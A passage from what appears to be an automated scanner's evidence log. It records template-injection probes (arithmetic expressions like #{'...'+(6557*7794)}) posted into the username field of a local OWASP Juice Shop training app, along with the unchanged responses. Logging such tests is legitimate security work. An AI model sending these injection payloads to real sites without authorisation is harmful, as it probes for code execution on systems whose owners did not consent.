+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: true condition, second form
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=%23%7B%27vrfd11bcccc%27%2B%286557%2A7794%29%7D⟧'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts:
+      - 'input, decoded: #{''vrfd11bcccc''+(6557*7794)}'
+      - 'input, decoded: username=#{''vrfd11bcccc''+(6557*7794)}'
+      - 'its computed result in the answer: no'
+      - 'Compared with the normal request in step 39: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 47
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 55
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=%23%7B%27vrfd11bcccc%27%2B%286557%2B7794%29%7D'
+      elapsed_ms: 23
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 07:36:59 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: false condition, second form
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=%23%7B%27vrfd11bcccc%27%2B%286557%2B7794%29%7D⟧'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts:
+      - 'input, decoded: #{''vrfd11bcccc''+(6557+7794)}'
+      - 'input, decoded: username=#{''vrfd11bcccc''+(6557+7794)}'
+      - 'its computed result in the answer: no'
+      - 'Compared with the normal request in step 39: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 53
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 55
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=%23%7B%27vrfd11bcccc%27%2B%286557%2B7793%29%7D'
+      elapsed_ms: 15
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 07:37:00 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: false condition
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=%23%7B%27vrfd11bcccc%27%2B%286557%2B7793%29%7D⟧'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts:
+      - 'input, decoded: #{''vrfd11bcccc''+(6557+7793)}'
+      - 'input, decoded: username=#{''vrfd11bcccc''+(6557+7793)}'
+      - 'its computed result in the answer: no'
+      - 'Compared with the normal request in step 39: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 55
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 55
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=%23%7B%27vrfd11bcccc%27%2B%286557%2A7794%29%7D'
+      elapsed_ms: 14
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 07:37:00 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: true condition, second form
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=%23%7B%27vrfd11bcccc%27%2B%286557%2A7794%29%7D⟧'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts:
+      - 'input, decoded: #{''vrfd11bcccc''+(6557*7794)}'
+      - 'input, decoded: username=#{''vrfd11bcccc''+(6557*7794)}'
+      - 'its computed result in the answer: no'
+      - 'Compared with the normal request in step 39: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 57
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 55
+
+        content-type: application/x-www-form-urlencoded
+
+
+        username=%23%7B%27vrfd11bcccc%27%2B%286557%2B7794%29%7D'
+      elapsed_ms: 14
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 07:37:01 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: false condition, second form
+      request_excerpt: 'POST /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/x-www-form-urlencoded
+
+
+        ⟦username=%23%7B%27vrfd11bcccc%27%2B%286557%2B7794%29%7D⟧'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts:
+      - 'input, decoded: #{''vrfd11bcccc''+(6557+7794)}'
+      - 'input, decoded: username=#{''vrfd11bcccc''+(6557+7794)}'
+      - 'its computed result in the answer: no'
+      - 'Compared with the normal request in step 39: same status 302, the identical
+        answer, compared in code over the whole body.'
+      composed_by: verifier
+    - step: 46
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 19
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"1410-/Rt+RVpasXVkVy9e+OAwsIsAwJA"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 07:36:58 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        <!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon" href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field input { border: 1px solid #FFFFFF !important; border-radius:
+        4px !important; padding: 12px !important; font-size: 14px !important; color:
+        #FFFFFF !important; background: transparent !important; width: 100% !important;
+        box-sizing: border-box !important; height: auto !important; min-height: 44px
+        !important; }
+
+        .profile-field input::placeholder { color: rgba(255,255,255,0.5); font-size:
+        0.85em; }
+
+        .profile-field { margin-bottom: 12px; }
+
+        .brand { display: flex; align-items: center; gap: 8px; text-dec
+
+        [… characters 1 to 1500 shown of a 5136-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: '⟦HTTP/1.1 200 OK⟧
+
+        content-type: text/html; charset=utf-8
+
+
+        ⟦<!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon"⟧ href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field
+
+        […] excerpt; full record in HAR'
+      facts: []
+      composed_by: verifier
+    - step: 48
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 21
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"140d-9CF3iKpx0axz3KpwU/jeJ/1n2nM"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 07:36:59 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        <!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon" href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field input { border: 1px solid #FFFFFF !important; border-radius:
+        4px !important; padding: 12px !important; font-size: 14px !important; color:
+        #FFFFFF !important; background: transparent !important; width: 100% !important;
+        box-sizing: border-box !important; height: auto !important; min-height: 44px
+        !important; }
+
+        .profile-field input::placeholder { color: rgba(255,255,255,0.5); font-size:
+        0.85em; }
+
+        .profile-field { margin-bottom: 12px; }
+
+        .brand { display: flex; align-items: center; gap: 8px; text-dec
+
+        [… characters 1 to 1500 shown of a 5133-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: '⟦HTTP/1.1 200 OK⟧
+
+        content-type: text/html; charset=utf-8
+
+
+        ⟦<!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon"⟧ href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field
+
+        […] excerpt; full record in HAR'
+      facts: []
+      composed_by: verifier
+    - step: 50
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 18
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"13f8-+vkUjz8SlC2X74U7MRutdgoET5s"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 07:36:59 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        <!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon" href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field input { border: 1px solid #FFFFFF !important; border-radius:
+        4px !important; padding: 12px !important; font-size: 14px !important; color:
+        #FFFFFF !important; background: transparent !important; width: 100% !important;
+        box-sizing: border-box !important; height: auto !important; min-height: 44px
+        !important; }
+
+        .profile-field input::placeholder { color: rgba(255,255,255,0.5); font-size:
+        0.85em; }
+
+        .profile-field { margin-bottom: 12px; }
+
+        .brand { display: flex; align-items: center; gap: 8px; text-dec
+
+        [… characters 1 to 1500 shown of a 5112-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: '⟦HTTP/1.1 200 OK⟧
+
+        content-type: text/html; charset=utf-8
+
+
+        ⟦<!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon"⟧ href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field
+
+        […] excerpt; full record in HAR'
+      facts: []
+      composed_by: verifier
+    - step: 54
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 18
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"140d-fsNXcGNpIcc7IqnDcfSDHBtyPeY"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 07:37:00 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        <!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon" href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field input { border: 1px solid #FFFFFF !important; border-radius:
+        4px !important; padding: 12px !important; font-size: 14px !important; color:
+        #FFFFFF !important; background: transparent !important; width: 100% !important;
+        box-sizing: border-box !important; height: auto !important; min-height: 44px
+        !important; }
+
+        .profile-field input::placeholder { color: rgba(255,255,255,0.5); font-size:
+        0.85em; }
+
+        .profile-field { margin-bottom: 12px; }
+
+        .brand { display: flex; align-items: center; gap: 8px; text-dec
+
+        [… characters 1 to 1500 shown of a 5133-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: '⟦HTTP/1.1 200 OK⟧
+
+        content-type: text/html; charset=utf-8
+
+
+        ⟦<!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon"⟧ href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field
+
+        […] excerpt; full record in HAR'
+      facts: []
+      composed_by: verifier
+    - step: 56
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 18
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"1410-/Rt+RVpasXVkVy9e+OAwsIsAwJA"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 07:37:00 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        <!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon" href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field input { border: 1px solid #FFFFFF !important; border-radius:
+        4px !important; padding: 12px !important; font-size: 14px !important; color:
+        #FFFFFF !important; background: transparent !important; width: 100% !important;
+        box-sizing: border-box !important; height: auto !important; min-height: 44px
+        !important; }
+
+        .profile-field input::placeholder { color: rgba(255,255,255,0.5); font-size:
+        0.85em; }
+
+        .profile-field { margin-bottom: 12px; }
+
+        .brand { display: flex; align-items: center; gap: 8px; text-dec
+
+        [… characters 1 to 1500 shown of a 5136-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: '⟦HTTP/1.1 200 OK⟧
+
+        content-type: text/html; charset=utf-8
+
+
+        ⟦<!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon"⟧ href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field
+
+        […] excerpt; full record in HAR'
+      facts: []
+      composed_by: verifier
+    - step: 58
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 19
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"140d-9CF3iKpx0axz3KpwU/jeJ/1n2nM"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 07:37:01 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        <!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon" href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field input { border: 1px solid #FFFFFF !important; border-radius:
+        4px !important; padding: 12px !important; font-size: 14px !important; color:
+        #FFFFFF !important; background: transparent !important; width: 100% !important;
+        box-sizing: border-box !important; height: auto !important; min-height: 44px
+        !important; }
+
+        .profile-field input::placeholder { color: rgba(255,255,255,0.5); font-size:
+        0.85em; }
+
+        .profile-field { margin-bottom: 12px; }
+
+        .brand { display: flex; align-items: center; gap: 8px; text-dec
+
+        [… characters 1 to 1500 shown of a 5133-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      request_excerpt: 'GET /profile HTTP/1.1
+
+        authorization: [identity account-1]
+
+
+        '
+      response_excerpt: '⟦HTTP/1.1 200 OK⟧
+
+        content-type: text/html; charset=utf-8
+
+
+        ⟦<!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon"⟧ href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field
